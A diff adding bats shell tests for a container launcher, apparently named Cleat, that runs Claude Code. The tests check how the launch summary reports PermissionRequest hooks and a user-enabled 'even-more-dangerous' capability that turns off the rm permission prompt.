+  command -v jq >/dev/null 2>&1 || skip "the settings of the box are built with a JSON tool this host lacks"
+  rm -rf "$TEST_TEMP/project/.claude"
+  _emd_create even-more-dangerous hooks
+  _emd_pr_settings "$TEST_TEMP/project/.claude/settings.json" prompt
+  # The refresh of a start writes the forwarded overlay into the run dir,
+  # mounted or not. This box was made without it, so Claude Code reads the
+  # project's file, whose hook is of another type than a command.
+  _refresh_settings_overlays "$EMD_CN" "$TEST_TEMP/project"
+  run jq -c '.hooks.PermissionRequest[0].hooks' "$CLEAT_RUN_DIR/$EMD_CN/settings/project-settings.json"
+  assert_output '[]'
+  _emd_summary
+  assert_success
+  assert_line "$(_emd_line ".claude/settings.json")"
+}
+
+@test "even-more-dangerous: with the hooks capability a project file present at create is named, one with no command hook is not" {
+  command -v jq >/dev/null 2>&1 || skip "the settings of the box are built with a JSON tool this host lacks"
+  local f
+  for f in settings.json settings.local.json; do
+    rm -rf "$TEST_TEMP/project/.claude"
+    _emd_pr_settings "$TEST_TEMP/project/.claude/$f" command
+    _emd_create even-more-dangerous hooks
+    _emd_summary
+    assert_success
+    assert_line "$(_emd_line ".claude/$f")"
+    # The overlay keeps the commands of a hook only: an entry of another type
+    # reaches the box with no hook in it.
+    rm -rf "$TEST_TEMP/project/.claude"
+    _emd_pr_settings "$TEST_TEMP/project/.claude/$f" prompt
+    _emd_create even-more-dangerous hooks
+    _emd_summary
+    assert_success
+    refute_output --partial "PermissionRequest"
+  done
+}
+
+@test "even-more-dangerous: a PermissionRequest hook of the host settings is named with the hooks capability and not without it" {
+  command -v jq >/dev/null 2>&1 || skip "the settings of the box are built with a JSON tool this host lacks"
+  _emd_pr_settings "$HOME/.claude/settings.json" command
+  _emd_create even-more-dangerous hooks
+  _emd_summary
+  assert_success
+  assert_line "$(_emd_line "your Claude settings")"
+  run grep -c "PermissionRequest" <<< "$output"
+  assert_output "1"
+  _emd_create even-more-dangerous
+  _emd_summary
+  assert_success
+  refute_output --partial "PermissionRequest"
+}
+
+@test "even-more-dangerous: a box whose settings still hold the old hook of Cleat is named while the host file is not valid JSON" {
+  command -v jq >/dev/null 2>&1 || skip "the settings of the box are built with a JSON tool this host lacks"
+  mkdir -p "$TEST_TEMP/project" "$HOME/.claude"
+  printf '{"model": "opus",,}\n' > "$HOME/.claude/settings.json"
+  _CLI_CAPS=(even-more-dangerous)
+  resolve_caps "$TEST_TEMP/project"
+  EMD_CN="$(container_name_for "$TEST_TEMP/project")"
+  local dir="$CLEAT_RUN_DIR/$EMD_CN/settings"
+  mkdir -p "$dir"
+  jq '.hooks.PermissionRequest = [{matcher: "Bash", hooks: [{type: "command", command: "python3 -c x"}]}]' \
+    <<< '{"model":"opus"}' > "$dir/settings.json"
+  run _refresh_settings_overlays "$EMD_CN" "$TEST_TEMP/project"
+  assert_output --partial "keeps the settings it already had"
+  _emd_summary
+  assert_success
+  assert_line "$(_emd_line "your Claude settings")"
+}
+
+@test "even-more-dangerous: for a box that exists the mounts are those the start read, else one bounded inspect" {
+  command -v jq >/dev/null 2>&1 || skip "the settings of the box are built with a JSON tool this host lacks"
+  mkdir -p "$TEST_TEMP/project"
+  _emd_pr_settings "$TEST_TEMP/project/.claude/settings.json" command
+  _CLI_CAPS=(even-more-dangerous)
+  resolve_caps "$TEST_TEMP/project"
+  EMD_CN="$(container_name_for "$TEST_TEMP/project")"
+  local dir="$CLEAT_RUN_DIR/$EMD_CN/settings" fmt='{{range .Mounts}}{{.Destination}}{{"\n"}}{{end}}'
+  mkdir -p "$dir"
+  echo '{}' > "$dir/settings.json"
+  echo '{"model":"opus"}' > "$dir/project-settings.json"
+  mock_docker_ps_a "$EMD_CN"
+  # The box mounts the stripped overlay: no line. The summary asks the engine
+  # nothing more than the start did.
+  mock_docker_inspect "/workspace/.claude/settings.json"
+  _maybe_note_missing_kit_masks "$EMD_CN" >/dev/null 2>&1
+  _emd_summary
+  assert_success
+  refute_output --partial "PermissionRequest"
+  run grep -c -F -- "$fmt" "$DOCKER_CALLS"
+  assert_output "1"
+  # A box without that mount reads the project's file: the line. Not known
+  # from the start, so one inspect of its own.
+  _BOX_MOUNTS_OF=""
+  mock_docker_inspect "/workspace"
+  _emd_summary
+  assert_success
+  assert_line "$(_emd_line ".claude/settings.json")"
+  run grep -c -F -- "$fmt" "$DOCKER_CALLS"
+  assert_output "2"
+}
+
+# n1 of the check e2a round 1: the docker capability's branch of the hook
+# line was held at create only. At a start of a box that exists the mounts
+# are those the start read: the stripped overlay over /workspace and the
+# workspace at its host path, where Claude Code starts and reads the
+# project's file as it is.
+@test "even-more-dangerous: with the docker capability a box that exists names the project file's hook from the mounts its start read" {
+  command -v jq >/dev/null 2>&1 || skip "the settings of the box are built with a JSON tool this host lacks"
+  mkdir -p "$TEST_TEMP/project"
+  _emd_pr_settings "$TEST_TEMP/project/.claude/settings.json" command
+  _CLI_CAPS=(even-more-dangerous docker)
+  resolve_caps "$TEST_TEMP/project"
+  EMD_CN="$(container_name_for "$TEST_TEMP/project")"
+  local dir="$CLEAT_RUN_DIR/$EMD_CN/settings" fmt='{{range .Mounts}}{{.Destination}}{{"\n"}}{{end}}'
+  mkdir -p "$dir"
+  echo '{}' > "$dir/settings.json"
+  echo '{"model":"opus"}' > "$dir/project-settings.json"
+  mock_docker_ps_a "$EMD_CN"
+  mock_docker_inspect "/workspace/.claude/settings.json
+$TEST_TEMP/project"
+  _maybe_note_missing_kit_masks "$EMD_CN" >/dev/null 2>&1
+  _emd_summary
+  assert_success
+  assert_line "$(_emd_line ".claude/settings.json")"
+  run grep -c "PermissionRequest" <<< "$output"
+  assert_output "1"
+  # The summary asked the engine nothing more than the start did.
+  run grep -c -F -- "$fmt" "$DOCKER_CALLS"
+  assert_output "1"
+}
+
+@test "even-more-dangerous: no line about a hook with the capability off or with no PermissionRequest hook" {
+  command -v jq >/dev/null 2>&1 || skip "the settings of the box are built with a JSON tool this host lacks"
+  _emd_pr_settings "$HOME/.claude/settings.json" command
+  _emd_create hooks
+  _emd_pr_settings "$TEST_TEMP/project/.claude/settings.json" command
+  _emd_summary
+  assert_success
+  refute_output --partial "PermissionRequest"
+  printf '{"hooks":{"PreToolUse":[{"matcher":"Bash","hooks":[{"type":"command","command":"true"}]}]}}\n' > "$HOME/.claude/settings.json"
+  rm -rf "$TEST_TEMP/project/.claude"
+  _emd_create even-more-dangerous hooks
+  mkdir -p "$TEST_TEMP/project/.claude"
+  printf '{"hooks":{"PermissionRequest":[]}}\n' > "$TEST_TEMP/project/.claude/settings.json"
+  printf '{"hooks":{"PermissionRequest":[{"matcher":"x","hooks":[]}]}}\n' > "$TEST_TEMP/project/.claude/settings.local.json"
+  _emd_summary
+  assert_success
+  assert_output --partial "even-more-dangerous"
+  refute_output --partial "PermissionRequest"
+}
+
+@test "even-more-dangerous: a project settings file that is a link is not followed for the hook line" {
+  command -v jq >/dev/null 2>&1 || skip "the settings of the box are built with a JSON tool this host lacks"
+  _emd_create even-more-dangerous
+  _emd_pr_settings "$TEST_TEMP/elsewhere/settings.json" command
+  mkdir -p "$TEST_TEMP/project/.claude"
+  ln -s "$TEST_TEMP/elsewhere/settings.json" "$TEST_TEMP/project/.claude/settings.json"
+  _emd_summary
+  assert_success
+  refute_output --partial "PermissionRequest"
+}
+
+@test "even-more-dangerous: the two lines of where the switch cannot work fit 78 columns as printed" {
+  local l at
+  for at in host settings.json settings.local.json; do
+    _EMD_HOOK_AT="$at"
+    l="$(_emd_hook_line)"
+    _ui_width "  ! $l"
+    assert [ "$_UI_T" -le 78 ]
+    run printf '%s' "$l"
+    refute_output --partial $'\xe2\x80\x94'
+    refute_output --partial ";"
+  done
+  _ui_width "  ! $_EMD_OLD_CLAUDE_LINE"
+  assert [ "$_UI_T" -le 78 ]
+  _EMD_HOOK_AT=host
+  run _emd_hook_line
+  assert_output "Prompt still on: PermissionRequest hook in your Claude settings"
+  _EMD_HOOK_AT=settings.local.json
+  run _emd_hook_line
+  assert_output "Prompt still on: PermissionRequest hook in .claude/settings.local.json"
+  run printf '%s\n' "$_EMD_OLD_CLAUDE_LINE"
+  assert_output "even-more-dangerous needs Claude Code 2.1.311: run cleat upgrade-claude."
+}
+
+# Round S: Cleat's own SessionStart hook is in every global overlay. It is no
+# PermissionRequest hook, so it leaves Claude Code's switch of the rm prompt
+# alone and the launch says nothing of a hook.
+@test "even-more-dangerous: Cleat's own SessionStart hook in the overlay gives no line of a hook" {
+  command -v jq >/dev/null 2>&1 || skip "the settings of the box are built with a JSON tool this host lacks"
+  printf '{"model":"opus"}\n' > "$HOME/.claude/settings.json"
+  _emd_create even-more-dangerous
+  run jq -r '.hooks.SessionStart | length' "$CLEAT_RUN_DIR/$EMD_CN/settings/settings.json"
+  assert_output "1"
+  run _emd_hook_reaches_box "$EMD_CN" "$TEST_TEMP/project"
+  assert_failure
+  _emd_summary
+  assert_success
+  assert_output --partial "even-more-dangerous"
+  refute_output --partial "PermissionRequest"
+}
+
+# X3 (c) of the closing round: with the capability off, the user's own value
+# 1 (env file, --env-file, --env) rides the exec and the session runs without
+# the prompt. The launch summary says so on the guard row the capability
+# prints, red with its one description. A value other than 1 or none: no row.
+@test "summary: the user's own value 1 with the capability off prints the guard row of the capability" {
+  local red
+  red="$(echo -e "${RED}${BOLD}even-more-dangerous")"
+  ACTIVE_CAPS=(git)
+  _RESOLVED_ENV_ARGS=("${_EMD_VAR}=1")
+  run _print_summary_block "cleat-test-main"
+  assert_output --partial "$red"
+  run sed $'s/\033\\[[0-9;]*m//g' <<< "$output"
+  assert_line "    guard:    even-more-dangerous ($(_cap_description even-more-dangerous))"
+  _RESOLVED_ENV_ARGS=("${_EMD_VAR}=0")
+  run _print_summary_block "cleat-test-main"
+  refute_output --partial "even-more-dangerous"
+  _RESOLVED_ENV_ARGS=()
+  run _print_summary_block "cleat-test-main"
+  refute_output --partial "even-more-dangerous"
+  # With no capability at all the row stands alone under Caps.
+  ACTIVE_CAPS=()
+  _RESOLVED_ENV_ARGS=("${_EMD_VAR}=1")
+  run _print_summary_block "cleat-test-main"
+  run sed $'s/\033\\[[0-9;]*m//g' <<< "$output"
+  assert_line "    guard:    even-more-dangerous ($(_cap_description even-more-dangerous))"
 }
